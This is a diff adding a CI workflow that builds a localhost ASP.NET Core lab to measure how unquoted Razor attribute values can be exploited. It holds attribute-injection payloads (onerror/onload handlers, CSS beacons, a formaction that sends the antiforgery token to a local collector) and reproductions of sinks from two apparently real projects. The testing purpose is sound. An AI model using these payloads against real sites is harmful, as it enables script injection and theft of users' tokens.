@@ -1,0 +1,1222 @@
+name: E162 R3 ceiling - no-click CSP effect, sampled prevalence, unprivileged-sink trace
+run-name: E162 R3 unquoted attribute - no-click beacon, sampled prevalence, writer trace
+on:
+  push:
+    branches:
+      - e162-r3-*
+  workflow_dispatch:
+permissions:
+  contents: read
+concurrency:
+  group: e162-r3-unquoted-attr
+  cancel-in-progress: false
+env:
+  DOTNET_CLI_TELEMETRY_OPTOUT: "1"
+  DOTNET_NOLOGO: "1"
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 45
+    steps:
+      - uses: actions/setup-dotnet@v4
+        with:
+          dotnet-version: |
+            10.0.x
+            11.0.x
+      - name: Materialize lab (self-contained)
+        shell: bash
+        run: |
+          set -euo pipefail
+          ROOT=/tmp/e162r3
+          rm -rf "$ROOT"
+          mkdir -p "$ROOT/app/Pages/Csp" "$ROOT/test"
+          cat > "$ROOT/app/App.csproj" <<'E162R3F01'
+          <Project Sdk="Microsoft.NET.Sdk.Web">
+            <PropertyGroup>
+              <TargetFrameworks>net10.0;net11.0</TargetFrameworks>
+              <AssemblyName>E162R3App</AssemblyName>
+              <RootNamespace>E162R3</RootNamespace>
+              <ImplicitUsings>enable</ImplicitUsings>
+              <Nullable>enable</Nullable>
+              <NoWarn>CS8618</NoWarn>
+            </PropertyGroup>
+          </Project>
+          E162R3F01
+          cat > "$ROOT/app/Program.cs" <<'E162R3F02'
+          using System.Collections.Concurrent;
+          using System.Diagnostics;
+          using System.Runtime.InteropServices;
+          using System.Security.Claims;
+          using System.Text.Encodings.Web;
+          using Microsoft.AspNetCore.Authentication;
+          using Microsoft.AspNetCore.Mvc;
+          using Microsoft.AspNetCore.Mvc.Razor;
+          using Microsoft.AspNetCore.Mvc.ModelBinding;
+          using Microsoft.AspNetCore.Mvc.RazorPages;
+          using Microsoft.AspNetCore.Mvc.Rendering;
+          using Microsoft.AspNetCore.Mvc.ViewFeatures;
+          using Microsoft.Extensions.Options;
+
+          var state = Environment.GetEnvironmentVariable("E162_STATE") ?? "/tmp/e162r3/state";
+          Directory.CreateDirectory(state);
+          var auditPath = Path.Combine(state, "audit.log");
+          var collectPath = Path.Combine(state, "collect.txt");
+          Store.Reset();
+
+          var builder = WebApplication.CreateBuilder(args);
+          builder.Logging.ClearProviders();
+          builder.Services.AddRazorPages();
+          builder.Services.AddAuthentication("labheader")
+              .AddScheme<AuthenticationSchemeOptions, LabHeaderHandler>("labheader", _ => { });
+          builder.Services.AddAuthorization();
+
+          var app = builder.Build();
+          app.UseAuthentication();
+          app.UseAuthorization();
+
+          // The compiled .cshtml page classes are executed directly: the emitted markup comes from the
+          // generated BeginWriteAttribute calls and the shipped HtmlEncoder (no MVC page-routing layer).
+          static async Task<IResult> Exec(HttpContext ctx, RazorPageBase page, ViewDataDictionary vd)
+          {
+              var sw = new StringWriter();
+              page.ViewContext = new ViewContext { HttpContext = ctx, Writer = sw };
+              page.HtmlEncoder = HtmlEncoder.Default;
+              await page.ExecuteAsync();
+              return Results.Content(sw.ToString(), "text/html; charset=utf-8");
+          }
+
+          app.MapGet("/NoClick", (HttpContext ctx, string? v, string? kind, int quoted = 0, int csp = 1) =>
+          {
+              var model = new E162R3.Pages.NoClickModel();
+              model.PageContext = new PageContext { HttpContext = ctx };
+              model.OnGet(v, kind, quoted, csp);
+              var vd = new ViewDataDictionary<E162R3.Pages.NoClickModel>(new EmptyModelMetadataProvider(), new ModelStateDictionary()) { Model = model };
+              var pc = new PageContext { HttpContext = ctx, ViewData = vd };
+              var page = new E162R3.Pages.NoClick { PageContext = pc };
+              return Exec(ctx, page, vd);
+          });
+
+          app.MapGet("/Csp/Users", (HttpContext ctx, string? csp = "1") => RenderCsp(ctx, csp, quoted: false));
+          app.MapGet("/Csp/UsersQuoted", (HttpContext ctx, string? csp = "1") => RenderCsp(ctx, csp, quoted: true));
+
+          app.MapGet("/RealWorld/Jpsmith", (HttpContext ctx, string? filter, int img = 0) =>
+          {
+              var model = new E162R3.Pages.RealWorldJpsmithModel();
+              model.PageContext = new PageContext { HttpContext = ctx };
+              model.OnGet(filter, img);
+              var vd = new ViewDataDictionary<E162R3.Pages.RealWorldJpsmithModel>(new EmptyModelMetadataProvider(), new ModelStateDictionary()) { Model = model };
+              var pc = new PageContext { HttpContext = ctx, ViewData = vd };
+              var page = new E162R3.Pages.RealWorldJpsmith { PageContext = pc };
+              return Exec(ctx, page, vd);
+          });
+
+          app.MapGet("/RealWorld/Egitim", (HttpContext ctx, string? video, int quoted = 0) =>
+          {
+              var model = new E162R3.Pages.RealWorldEgitimModel();
+              model.PageContext = new PageContext { HttpContext = ctx };
+              model.OnGet(video, quoted);
+              var vd = new ViewDataDictionary<E162R3.Pages.RealWorldEgitimModel>(new EmptyModelMetadataProvider(), new ModelStateDictionary()) { Model = model };
+              var pc = new PageContext { HttpContext = ctx, ViewData = vd };
+              var page = new E162R3.Pages.RealWorldEgitim { PageContext = pc };
+              return Exec(ctx, page, vd);
+          });
+
+          Task<IResult> RenderCsp(HttpContext ctx, string? csp, bool quoted)
+          {
+              if (!ctx.User.IsInRole("admin")) return Task.FromResult(Results.StatusCode(403));
+              var model = new E162R3.Pages.Csp.UsersModel();
+              model.PageContext = new PageContext { HttpContext = ctx };
+              model.OnGet(csp);
+              model.Token = ctx.RequestServices.GetRequiredService<Microsoft.AspNetCore.Antiforgery.IAntiforgery>()
+                  .GetAndStoreTokens(ctx).RequestToken ?? "";
+              var vd = new ViewDataDictionary<E162R3.Pages.Csp.UsersModel>(new EmptyModelMetadataProvider(), new ModelStateDictionary()) { Model = model };
+              var pc = new PageContext { HttpContext = ctx, ViewData = vd };
+              RazorPageBase page = quoted
+                  ? new E162R3.Pages.Csp.UsersQuoted { PageContext = pc }
+                  : new E162R3.Pages.Csp.Users { PageContext = pc };
+              return Exec(ctx, page, vd);
+          }
+
+          app.MapGet("/api/whoami", (HttpContext ctx) =>
+              Results.Text($"user={ctx.User.Identity?.Name ?? "anon"};role={(ctx.User.IsInRole("admin") ? "admin" : "user")}"));
+          app.MapGet("/api/store", () => Results.Json(Store.Users
+              .OrderBy(k => k.Key)
+              .ToDictionary(k => k.Key, k => new { bio = k.Value.Bio, role = k.Value.Role })));
+          app.MapGet("/api/env", () =>
+          {
+              var asm = typeof(Microsoft.AspNetCore.Mvc.Razor.RazorPage).Assembly;
+              var enc = typeof(System.Text.Encodings.Web.HtmlEncoder).Assembly;
+              static string Sha(string p) => Convert.ToHexString(
+                  System.Security.Cryptography.SHA256.HashData(File.ReadAllBytes(p)));
+              return Results.Text(
+                  $"framework={RuntimeInformation.FrameworkDescription}\n" +
+                  $"mvcRazor={asm.GetName().Version} file={FileVersionInfo.GetVersionInfo(asm.Location).FileVersion} sha256={Sha(asm.Location)}\n" +
+                  $"enc={enc.GetName().Version} file={FileVersionInfo.GetVersionInfo(enc.Location).FileVersion} sha256={Sha(enc.Location)}\n");
+          });
+          app.MapGet("/audit", () => Results.Text(File.Exists(auditPath) ? File.ReadAllText(auditPath) : ""));
+          app.MapPost("/Collect", async (HttpContext ctx) =>
+          {
+              using var rdr = new StreamReader(ctx.Request.Body);
+              var body = await rdr.ReadToEndAsync();
+              File.AppendAllText(collectPath, $"{DateTime.UtcNow:O} POST body_len={body.Length}\n{body}\n");
+              Audit($"COLLECT_POST bytes={body.Length}");
+              return Results.Text("ok");
+          });
+          app.MapGet("/nope.png", () => Results.StatusCode(404));
+          app.Run();
+
+          void Audit(string line) => File.AppendAllText(auditPath, $"{DateTime.UtcNow:O} {line}\n");
+
+          static class Store
+          {
+              public sealed class Rec { public string Bio { get; set; } = ""; public string Role { get; set; } = "user"; }
+              public static readonly ConcurrentDictionary<string, Rec> Users = new();
+              public static void Reset()
+              {
+                  Users.Clear();
+                  Users["admin"] = new Rec { Bio = "site owner", Role = "admin" };
+                  Users["alice"] = new Rec { Bio = "climber", Role = "user" };
+                  Users["mallory"] = new Rec { Bio = "plain bio", Role = "user" };
+                  Users["cspx"] = new Rec { Bio = Environment.GetEnvironmentVariable("E162_CLICK_PAYLOAD") ?? "", Role = "user" };
+              }
+          }
+
+          sealed class LabHeaderHandler : AuthenticationHandler<AuthenticationSchemeOptions>
+          {
+              public LabHeaderHandler(IOptionsMonitor<AuthenticationSchemeOptions> options, ILoggerFactory logger, UrlEncoder encoder)
+                  : base(options, logger, encoder) { }
+              protected override Task<AuthenticateResult> HandleAuthenticateAsync()
+              {
+                  var u = Request.Headers["X-Lab-User"].ToString();
+                  if (string.IsNullOrWhiteSpace(u)) return Task.FromResult(AuthenticateResult.NoResult());
+                  var role = Store.Users.TryGetValue(u, out var rec) ? rec.Role : "user";
+                  var id = new ClaimsIdentity(
+                      new[] { new Claim(ClaimTypes.Name, u), new Claim(ClaimTypes.Role, role) }, "labheader");
+                  return Task.FromResult(AuthenticateResult.Success(
+                      new AuthenticationTicket(new ClaimsPrincipal(id), "labheader")));
+              }
+          }
+          E162R3F02
+          cat > "$ROOT/app/Pages/_ViewImports.cshtml" <<'E162R3F03'
+          @using E162R3
+          @namespace E162R3.Pages
+          @addTagHelper *, Microsoft.AspNetCore.Mvc.TagHelpers
+          E162R3F03
+          cat > "$ROOT/app/Pages/NoClick.cshtml" <<'E162R3F04'
+          @page "/NoClick"
+          @model E162R3.Pages.NoClickModel
+          <!DOCTYPE html>
+          <html><head><title>NoClick</title></head>
+          <body>
+          <h1>Profile</h1>
+          @if (Model.Kind == "img")
+          {
+              if (Model.Quoted)
+              {
+                  <img class="avatar" src="@Model.V" />
+              }
+              else
+              {
+                  <img class="avatar" src=@Model.V />
+              }
+          }
+          else
+          {
+              if (Model.Quoted)
+              {
+                  <div class="card" data-u="@Model.V">hello</div>
+              }
+              else
+              {
+                  <div class="card" data-u=@Model.V>hello</div>
+              }
+          }
+          </body></html>
+          E162R3F04
+          cat > "$ROOT/app/Pages/NoClick.cshtml.cs" <<'E162R3F05'
+          using Microsoft.AspNetCore.Mvc.RazorPages;
+
+          namespace E162R3.Pages;
+
+          public class NoClickModel : PageModel
+          {
+              public string V { get; set; } = "";
+              public string Kind { get; set; } = "div";
+              public bool Quoted { get; set; }
+              public string Policy { get; set; } = "";
+
+              public void OnGet(string? v, string? kind, int quoted = 0, int csp = 1)
+              {
+                  V = v ?? "";
+                  Kind = kind == "img" ? "img" : "div";
+                  Quoted = quoted == 1;
+                  Policy = csp switch
+                  {
+                      1 => "script-src 'self'",
+                      2 => "script-src 'self'; style-src 'self'",
+                      3 => "script-src 'self'; img-src 'self'",
+                      4 => "default-src 'self'",
+                      _ => ""
+                  };
+                  if (Policy.Length > 0) Response.Headers["Content-Security-Policy"] = Policy;
+              }
+          }
+          E162R3F05
+          cat > "$ROOT/app/Pages/Csp/Users.cshtml" <<'E162R3F06'
+          @page "/Csp/Users"
+          @model E162R3.Pages.Csp.UsersModel
+          @attribute [Microsoft.AspNetCore.Authorization.Authorize(Roles = "admin")]
+          <!DOCTYPE html>
+          <html><head><title>CSP</title></head>
+          <body>
+          <h1>Users</h1>
+          <form method="post" action="/Csp/Users?handler=Grant">
+            <input name="user" value="alice" />
+            <input type="hidden" name="__RequestVerificationToken" value="@Model.Token" />
+            <button type="submit">Grant admin</button>
+            <ul>
+          @foreach (var u in Model.Users)
+          {
+            <li><input data-user="@u.Name" class="bio" readonly value=@u.Bio /></li>
+          }
+            </ul>
+          </form>
+          </body></html>
+          E162R3F06
+          cat > "$ROOT/app/Pages/Csp/Users.cshtml.cs" <<'E162R3F07'
+          using Microsoft.AspNetCore.Mvc.RazorPages;
+
+          namespace E162R3.Pages.Csp;
+
+          public class UsersModel : PageModel
+          {
+              public List<UserRow> Users { get; set; } = new();
+              public string Policy { get; set; } = "";
+              public string Token { get; set; } = "";
+
+              public void OnGet(string? csp)
+              {
+                  Policy = csp switch
+                  {
+                      "1" => "script-src 'self'",
+                      "2" => "script-src 'self'; form-action 'self'",
+                      _ => ""
+                  };
+                  if (Policy.Length > 0) Response.Headers["Content-Security-Policy"] = Policy;
+                  Users = Store.Users.OrderBy(k => k.Key)
+                      .Select(k => new UserRow(k.Key, k.Value.Bio, k.Value.Role)).ToList();
+              }
+          }
+
+          public record UserRow(string Name, string Bio, string Role);
+          E162R3F07
+          cat > "$ROOT/app/Pages/Csp/UsersQuoted.cshtml" <<'E162R3F08'
+          @page "/Csp/UsersQuoted"
+          @model E162R3.Pages.Csp.UsersModel
+          @attribute [Microsoft.AspNetCore.Authorization.Authorize(Roles = "admin")]
+          <!DOCTYPE html>
+          <html><head><title>CSP</title></head>
+          <body>
+          <h1>Users</h1>
+          <form method="post" action="/Csp/Users?handler=Grant">
+            <input name="user" value="alice" />
+            <input type="hidden" name="__RequestVerificationToken" value="@Model.Token" />
+            <button type="submit">Grant admin</button>
+            <ul>
+          @foreach (var u in Model.Users)
+          {
+            <li><input data-user="@u.Name" class="bio" readonly value="@u.Bio" /></li>
+          }
+            </ul>
+          </form>
+          </body></html>
+          E162R3F08
+          cat > "$ROOT/app/Pages/RealWorldJpsmith.cshtml" <<'E162R3F09'
+          @page "/RealWorld/Jpsmith"
+          @model E162R3.Pages.RealWorldJpsmithModel
+          <!DOCTYPE html>
+          <html><head><title>jpsmith</title></head>
+          <body>
+          <h1>Books</h1>
+          @if (Model.Img)
+          {
+              <img src=@Model.Prev />
+          }
+          else
+          {
+              <input id="PrevCheckState" name="PrevCheckState" type="hidden" value=@Model.Prev />
+          }
+          </body></html>
+          E162R3F09
+          cat > "$ROOT/app/Pages/RealWorldJpsmith.cshtml.cs" <<'E162R3F10'
+          using Microsoft.AspNetCore.Mvc.RazorPages;
+
+          namespace E162R3.Pages;
+
+          public class RealWorldJpsmithModel : PageModel
+          {
+              public string Prev { get; set; } = "";
+              public bool Img { get; set; }
+
+              public void OnGet(string? filter, int img = 0)
+              {
+                  // same shape as SortFilterPageOptions.GenerateCheckState():
+                  //   $"{(int)FilterBy},{FilterValue},{PageSize},{NumPages}"
+                  Prev = $"0,{filter ?? ""},10,5";
+                  Img = img == 1;
+              }
+          }
+          E162R3F10
+          cat > "$ROOT/app/Pages/RealWorldEgitim.cshtml" <<'E162R3F11'
+          @page "/RealWorld/Egitim"
+          @model E162R3.Pages.RealWorldEgitimModel
+          <!DOCTYPE html>
+          <html><head><title>egitim</title></head>
+          <body>
+          <h1>Video</h1>
+          @if (Model.Quoted)
+          {
+              <iframe width="560" height="315" src="@Model.Video" frameborder="0" gesture="media" allow="encrypted-media" allowfullscreen></iframe>
+          }
+          else
+          {
+              <iframe width="560" height="315" src=@Model.Video frameborder="0" gesture="media" allow="encrypted-media" allowfullscreen></iframe>
+          }
+          </body></html>
+          E162R3F11
+          cat > "$ROOT/app/Pages/RealWorldEgitim.cshtml.cs" <<'E162R3F12'
+          using Microsoft.AspNetCore.Mvc.RazorPages;
+
+          namespace E162R3.Pages;
+
+          public class RealWorldEgitimModel : PageModel
+          {
+              public string Video { get; set; } = "";
+              public bool Quoted { get; set; }
+
+              public void OnGet(string? video, int quoted = 0)
+              {
+                  // same expression as egitim5 Views/Video/Index.cshtml:48
+                  Video = (video ?? "").Replace("watch?v=", "embed/");
+                  Quoted = quoted == 1;
+              }
+          }
+          E162R3F12
+          cat > "$ROOT/test/collect.py" <<'E162R3F13'
+          import http.server, sys
+
+          port = int(sys.argv[1]); out = sys.argv[2]
+
+          def log(line):
+              with open(out, 'a', encoding='utf-8') as f:
+                  f.write(line + '\n')
+
+          class H(http.server.BaseHTTPRequestHandler):
+              def _meta(self):
+                  return (f"origin={self.headers.get('Origin','-')}|referer={self.headers.get('Referer','-')}"
+                          f"|dest={self.headers.get('Sec-Fetch-Dest','-')}|ua={self.headers.get('User-Agent','-')[:40]}")
+              def do_GET(self):
+                  log(f"--- GET {self.path} len=0 {self._meta()}")
+                  self.send_response(204)
+                  self.send_header('Content-Type', 'text/plain')
+                  self.end_headers()
+              def do_POST(self):
+                  n = int(self.headers.get('Content-Length', '0'))
+                  body = self.rfile.read(n).decode('utf-8', 'replace')
+                  log(f"--- POST {self.path} len={len(body)} {self._meta()}")
+                  log(body)
+                  self.send_response(200)
+                  self.send_header('Content-Type', 'text/html')
+                  self.end_headers()
+                  self.wfile.write(b"<html><body>ok</body></html>")
+              def log_message(self, *a):
+                  pass
+
+          http.server.HTTPServer(('127.0.0.1', port), H).serve_forever()
+          E162R3F13
+          cat > "$ROOT/test/parse.py" <<'E162R3F14'
+          import html.parser, sys, json
+
+          def attrs_of(path, pred):
+              class P(html.parser.HTMLParser):
+                  def __init__(self):
+                      super().__init__(convert_charrefs=True)
+                      self.hit = None
+                  def handle_starttag(self, tag, attrs):
+                      if self.hit is None and pred(tag, dict(attrs)):
+                          self.hit = (tag, attrs)
+              p = P()
+              p.feed(open(path, encoding='utf-8', errors='replace').read())
+              return p.hit
+
+          if __name__ == '__main__':
+              mode, path = sys.argv[1], sys.argv[2]
+              if mode == 'div':
+                  hit = attrs_of(path, lambda t, a: t == 'div' and 'data-u' in a)
+              elif mode == 'img':
+                  hit = attrs_of(path, lambda t, a: t == 'img')
+              elif mode == 'jpsmith':
+                  hit = attrs_of(path, lambda t, a: (t == 'input' and a.get('id') == 'PrevCheckState') or t == 'img')
+              elif mode == 'iframe':
+                  hit = attrs_of(path, lambda t, a: t == 'iframe')
+              elif mode == 'csp':
+                  hit = attrs_of(path, lambda t, a: t == 'input' and a.get('data-user') == 'cspx')
+              else:
+                  hit = None
+              if not hit:
+                  print(f"ARMPARSE|{mode}|none")
+              else:
+                  tag, attrs = hit
+                  print(f"ARMPARSE|{mode}|tag={tag}|attrs={','.join(n for n,_ in attrs)}"
+                        f"|style={'yes' if 'style' in dict(attrs) else 'no'}"
+                        f"|onerror={'yes' if 'onerror' in dict(attrs) else 'no'}"
+                        f"|autofocus={'yes' if 'autofocus' in dict(attrs) else 'no'}"
+                        f"|src={(dict(attrs).get('src') or '-')[:80]}")
+          E162R3F14
+          cat > "$ROOT/test/browser.mjs" <<'E162R3F15'
+          import { chromium } from 'playwright-core';
+          import fs from 'fs';
+
+          const chrome = process.env.CHROME;
+          const collectFile = process.env.COLLECT_FILE || '';
+          const mode = process.argv[2] || '';
+          const label = process.argv[3] || '';
+          const url = process.argv[4] || '';
+
+          const size = () => (collectFile && fs.existsSync(collectFile)) ? fs.statSync(collectFile).size : 0;
+          const out = (s) => console.log(s);
+          const browser = await chromium.launch({
+            executablePath: chrome,
+            args: ['--no-sandbox', '--disable-dev-shm-usage'],
+            headless: true,
+          });
+
+          async function nc() {
+            const ctx = await browser.newContext();
+            const page = await ctx.newPage();
+            const cons = []; const errs = [];
+            page.on('console', m => { const t = m.text(); if (/Content Security Policy|Refused/i.test(t)) cons.push(t.slice(0, 240)); });
+            page.on('pageerror', e => errs.push(String(e).slice(0, 120)));
+            const s0 = size();
+            await page.goto(url, { waitUntil: 'load' });
+            // deliberately NO click, NO key, NO script: wait for any render-triggered request
+            await page.waitForTimeout(2500);
+            const s1 = size();
+            const urlAfter = page.url();
+            const dom = await page.evaluate(() => {
+              const els = Array.from(document.querySelectorAll('.card,.avatar,iframe'));
+              const el = els[0];
+              return { tag: el ? el.tagName.toLowerCase() : 'none',
+                       attrs: el ? Array.from(el.attributes).map(a => a.name) : [],
+                       dataset: JSON.stringify(document.body.dataset) };
+            }).catch(() => ({ tag: 'err', attrs: [], dataset: 'err' }));
+            out(['NCARM', 'arm=' + label, 'delta=' + (s1 - s0),
+                 'url=' + (urlAfter === url ? 'same' : 'CHANGED:' + urlAfter.slice(0, 90)),
+                 'dom_tag=' + dom.tag, 'dom_attrs=' + ((dom.attrs || []).join(',') || 'none'),
+                 'dataset=' + (dom.dataset || 'none'),
+                 'csp_msgs=' + (cons.join('~') || 'none'), 'jserrors=' + (errs.join('~') || 'none')].join('|'));
+            await ctx.close();
+          }
+
+          async function click() {
+            const ctx = await browser.newContext({ extraHTTPHeaders: { 'X-Lab-User': 'admin' } });
+            const page = await ctx.newPage();
+            const cons = [];
+            page.on('console', m => { const t = m.text(); if (/Content Security Policy|Refused|blocked/i.test(t)) cons.push(t.slice(0, 240)); });
+            const s0 = size();
+            await page.goto(url, { waitUntil: 'load' });
+            await page.waitForTimeout(1500);
+            const s1 = size();                       // no interaction yet
+            let click = 'ok';
+            try { await page.click('input[data-user=cspx]', { noWaitAfter: true, timeout: 5000 }); }
+            catch (e) { click = 'err:' + String(e).slice(0, 80); }
+            await page.waitForTimeout(1800);
+            const s2 = size();
+            const body = collectFile && fs.existsSync(collectFile) ? fs.readFileSync(collectFile, 'utf8') : '';
+            const tok = (body.match(/__RequestVerificationToken/g) || []).length;
+            out(['CLICKARM', 'arm=' + label, 'before_click_delta=' + (s1 - s0),
+                 'after_click_delta=' + (s2 - s1), 'token_lines=' + tok, 'click=' + click,
+                 'url=' + page.url().slice(0, 110), 'csp_msgs=' + (cons.join('~') || 'none')].join('|'));
+            await ctx.close();
+          }
+
+          if (mode === 'nc') await nc();
+          else if (mode === 'click') await click();
+          else out('BROWSER|unknown-mode=' + mode);
+          await browser.close();
+          E162R3F15
+          cat > "$ROOT/drive-train.sh" <<'E162R3F16'
+          #!/usr/bin/env bash
+          # E162 R3 - one train: start app + collector once, run the no-click / click / sink-shape arms
+          set -uo pipefail
+          TRAIN=${1:?}; PORT=${2:?}; LAB=${3:?}
+          ROOT=/tmp/e162r3
+          BASE="http://127.0.0.1:$PORT"
+          COLPORT=$((PORT + 1000))
+          D="$ROOT/results-$LAB"
+          rm -rf "$D"; mkdir -p "$D"
+          export E162_STATE="$D/state"
+          export E162_CLICK_PAYLOAD="x type=image src=/nope.png formaction=http://127.0.0.1:$COLPORT/collect onerror=document.body.dataset.csp='ran'"
+          export ASPNETCORE_URLS="$BASE"
+          echo "E162|TRAIN_START|$LAB|fw=$TRAIN|utc=$(date -u +%Y-%m-%dT%H:%M:%SZ)"
+          dotnet "$ROOT/app/bin/Release/$TRAIN/E162R3App.dll" > "$D/app.log" 2>&1 &
+          APP_PID=$!
+          python3 "$ROOT/test/collect.py" "$COLPORT" "$D/collect.txt" > "$D/collector.log" 2>&1 &
+          COL_PID=$!
+          ready=no
+          for i in $(seq 1 60); do
+            if curl -sf -H 'X-Lab-User: admin' "$BASE/api/whoami" >/dev/null 2>&1; then ready=yes; break; fi
+            sleep 1
+          done
+          echo "E162|READY|$LAB|ready=$ready|app_pid=$APP_PID|collector_pid=$COL_PID"
+          if [ "$ready" != yes ]; then
+            tail -60 "$D/app.log" | sed "s/^/E162|APPLOG|$LAB|/"
+            kill $APP_PID $COL_PID 2>/dev/null; exit 1
+          fi
+          curl -s -H 'X-Lab-User: admin' "$BASE/api/env" | sed "s/^/E162|SERVEDBITS|$LAB|/"
+          q() { python3 -c 'import sys,urllib.parse; print(urllib.parse.quote(sys.argv[1], safe=""))' "$1"; }
+
+          nc_arm() { # label kind quoted csp payload
+            local lab=$1 kind=$2 quoted=$3 csp=$4 payload=$5
+            : > "$D/collect.txt"
+            local url="$BASE/NoClick?kind=$kind&quoted=$quoted&csp=$csp&v=$(q "$payload")"
+            curl -s "$url" -o "$D/$lab.html"
+            python3 "$ROOT/test/parse.py" "$kind" "$D/$lab.html" | sed "s/^/E162|SERVED|$LAB|$lab|/"
+            BASE="$BASE" COLLECT_FILE="$D/collect.txt" CHROME="$CHROME" node "$ROOT/test/browser.mjs" nc "$lab" "$url" 2>&1 | sed "s/^/E162|BROWSER|$LAB|/"
+            echo "E162|COLLECT|$LAB|arm=$lab|bytes=$(wc -c < "$D/collect.txt")"
+            sed "s/^/E162|COLLECT|$LAB|$lab|/" "$D/collect.txt" 2>/dev/null
+          }
+
+          for csp in 1 0 2 3 4; do
+            nc_arm "div_csp$csp" div 0 "$csp" "x style=background:url(http://127.0.0.1:$COLPORT/b/divcsp$csp);height:40px;width:120px"
+          done
+          nc_arm "div_csp1_q" div 1 1 "x style=background:url(http://127.0.0.1:$COLPORT/b/divcsp1q);height:40px;width:120px"
+          nc_arm "img_csp1" img 0 1 "x style=background:url(http://127.0.0.1:$COLPORT/b/imgcsp1);height:40px;width:120px"
+          nc_arm "img_csp1_q" img 1 1 "x style=background:url(http://127.0.0.1:$COLPORT/b/imgcsp1q);height:40px;width:120px"
+
+          click_arm() { # label page
+            local lab=$1 page=$2
+            : > "$D/collect.txt"
+            local url="$BASE/Csp/$page?csp=1"
+            curl -s -D "$D/$lab.headers" -H 'X-Lab-User: admin' "$url" -o "$D/$lab.html"
+            grep -i '^content-security-policy' "$D/$lab.headers" | tr -d '\r' | sed "s/^/E162|CSPHEADER|$LAB|$lab|/"
+            python3 "$ROOT/test/parse.py" csp "$D/$lab.html" | sed "s/^/E162|SERVED|$LAB|$lab|/"
+            BASE="$BASE" COLLECT_FILE="$D/collect.txt" CHROME="$CHROME" node "$ROOT/test/browser.mjs" click "$lab" "$url" 2>&1 | sed "s/^/E162|BROWSER|$LAB|/"
+            echo "E162|COLLECT|$LAB|arm=$lab|bytes=$(wc -c < "$D/collect.txt")"
+            head -c 400 "$D/collect.txt" | tr '\n' ' ' | sed "s/^/E162|COLLECTBODY|$LAB|$lab|/"
+            echo
+          }
+          click_arm "click_unquoted" "Users"
+          click_arm "click_quoted" "UsersQuoted"
+
+          # JonPSmith sink shape: hidden input vs img, same bytes (published line 56 reproduced)
+          JP="x onerror=document.body.dataset.jp='ran'"
+          for img in 0 1; do
+            lab="jp_img$img"
+            : > "$D/collect.txt"
+            url="$BASE/RealWorld/Jpsmith?img=$img&filter=$(q "$JP")"
+            curl -s "$url" -o "$D/$lab.html"
+            python3 "$ROOT/test/parse.py" jpsmith "$D/$lab.html" | sed "s/^/E162|SERVED|$LAB|$lab|/"
+            BASE="$BASE" COLLECT_FILE="$D/collect.txt" CHROME="$CHROME" node "$ROOT/test/browser.mjs" nc "$lab" "$url" 2>&1 | sed "s/^/E162|BROWSER|$LAB|/"
+          done
+
+          # egitim5 sink shape: iframe + onload, unquoted vs quoted (line 48 shape)
+          EG="../../NoClick onload=document.body.dataset.eg='ran'"
+          for quoted in 0 1; do
+            lab="eg_q$quoted"
+            : > "$D/collect.txt"
+            url="$BASE/RealWorld/Egitim?quoted=$quoted&video=$(q "$EG")"
+            curl -s "$url" -o "$D/$lab.html"
+            python3 "$ROOT/test/parse.py" iframe "$D/$lab.html" | sed "s/^/E162|SERVED|$LAB|$lab|/"
+            BASE="$BASE" COLLECT_FILE="$D/collect.txt" CHROME="$CHROME" node "$ROOT/test/browser.mjs" nc "$lab" "$url" 2>&1 | sed "s/^/E162|BROWSER|$LAB|/"
+          done
+
+          kill $APP_PID $COL_PID 2>/dev/null; wait $APP_PID $COL_PID 2>/dev/null
+          echo "E162|TRAIN_END|$LAB|utc=$(date -u +%Y-%m-%dT%H:%M:%SZ)"
+          E162R3F16
+          chmod +x "$ROOT/drive-train.sh"
+          echo "E162|MATERIALIZED|utc=$(date -u +%Y-%m-%dT%H:%M:%SZ)"
+          find "$ROOT" -type f | sort | sed "s/^/E162|FILE|/"
+      - name: Toolchain and served-bits identity
+        shell: bash
+        run: |
+          set -uo pipefail
+          echo "E162|TOOLCHAIN|utc=$(date -u +%Y-%m-%dT%H:%M:%SZ)"
+          dotnet --version
+          dotnet --list-sdks
+          dotnet --list-runtimes | grep -E "AspNetCore|NETCore" || true
+          DR=""
+          for d in /usr/share/dotnet /usr/lib/dotnet "$(dirname "$(dirname "$(command -v dotnet)")")"; do
+            if [ -d "$d/shared/Microsoft.AspNetCore.App" ]; then DR="$d"; break; fi
+          done
+          echo "E162|DOTNET_ROOT=$DR"
+          for v in $(ls "$DR/shared/Microsoft.AspNetCore.App" 2>/dev/null | sort -V); do
+            for f in Microsoft.AspNetCore.Mvc.Razor.dll Microsoft.AspNetCore.Mvc.RazorPages.dll; do
+              p="$DR/shared/Microsoft.AspNetCore.App/$v/$f"
+              if [ -f "$p" ]; then echo "E162|SERVEDBITS|train=$v|file=$f|sha256=$(sha256sum "$p" | cut -d" " -f1)"; fi
+            done
+            r="$DR/shared/Microsoft.NETCore.App/$v/System.Text.Encodings.Web.dll"
+            if [ -f "$r" ]; then echo "E162|SERVEDBITS|train=$v|file=System.Text.Encodings.Web.dll|sha256=$(sha256sum "$r" | cut -d" " -f1)"; fi
+          done
+      - name: Build both trains; capture codegen and diagnostics
+        shell: bash
+        run: |
+          set -uo pipefail
+          ROOT=/tmp/e162r3
+          cd "$ROOT/app"
+          dotnet build -c Release -v m -p:EmitCompilerGeneratedFiles=true -p:CompilerGeneratedFilesOutputPath=obj/gen > "$ROOT/build.log" 2>&1
+          echo "E162|BUILD_EXIT=$?"
+          echo "E162|WARN_COUNT=$(grep -c ': warning' "$ROOT/build.log" || true)"
+          echo "E162|ERROR_COUNT=$(grep -c ': error' "$ROOT/build.log" || true)"
+          grep -iE ': error|: warning' "$ROOT/build.log" | head -20 || true
+          for fw in net11.0 net10.0; do
+            echo "E162|BINARY|fw=$fw|present=$([ -f "$ROOT/app/bin/Release/$fw/E162R3App.dll" ] && echo yes || echo no)"
+          done
+          for f in $(find "$ROOT/app/obj/gen" \( -name "NoClick_cshtml.g.cs" -o -name "RealWorldJpsmith_cshtml.g.cs" -o -name "RealWorldEgitim_cshtml.g.cs" -o -name "Users_cshtml.g.cs" \) | sort); do
+            echo "E162|GENFILE|$(basename "$f")"
+            grep -nE 'BeginWriteAttribute\("(data-u|src|value|style)"' "$f" | sed "s/^/E162|CODEGEN|  /" || true
+          done
+      - name: Browser driver install
+        shell: bash
+        run: |
+          set -uo pipefail
+          ROOT=/tmp/e162r3
+          cd "$ROOT/test"
+          npm init -y > /dev/null 2>&1
+          npm i --no-audit --no-fund playwright-core > "$ROOT/npm.log" 2>&1
+          echo "E162|NPM_EXIT=$?"
